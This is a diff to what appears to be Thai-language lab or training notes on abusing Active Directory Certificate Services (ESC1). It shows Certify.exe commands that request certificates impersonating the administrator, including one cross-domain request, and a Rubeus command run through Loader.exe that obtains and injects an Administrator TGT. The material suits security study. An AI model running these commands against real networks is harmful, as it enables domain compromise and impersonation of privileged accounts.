@@ -44,8 +44,9 @@ Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template
 C:\AD\Tools\Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:HTTPSCertificates /altname:administrator /sid:S-1-5-21-719815819-3726368948-3917688648-500 > C:\AD\Tools\esc1.pem
 ```
 
+ข้ามโดเมน
 ```powershell
-C:\AD\Tools\Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:HTTPSCertificates /altname:moneycorp.local\administrator /sid:S-1-5-21-335606122-960912869-3279953914 > C:\AD\Tools\esc1EA.pem
+C:\AD\Tools\Certify.exe request /ca:mcorp-dc.moneycorp.local\moneycorp-MCORP-DC-CA /template:HTTPSCertificates /altname:moneycorp.local\administrator /sid:S-1-5-21-335606122-960912869-3279953914-500 > C:\AD\Tools\esc1EA.pem
 ```
 
 → ได้ **cert.pem** มาครับ
@@ -66,7 +67,7 @@ Rubeus.exe asktgt /user:administrator /certificate:esc1.pfx /password:SecretPass
 ```
 
 ```powershell
-C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:moneycorp.local\Administrator /dc:mcorp-dc.moneycorp.local /certificate:C:\AD\Tools\esc1.pfx /password:123456 /ptt
+C:\AD\Tools\Loader.exe -path C:\AD\Tools\Rubeus.exe -args asktgt /user:moneycorp.local\administrator /dc:mcorp-dc.moneycorp.local /certificate:C:\AD\Tools\esc1.pfx /password:123456 /ptt
 ```
 
 → ได้ TGT ของ Administrator เลยครับ
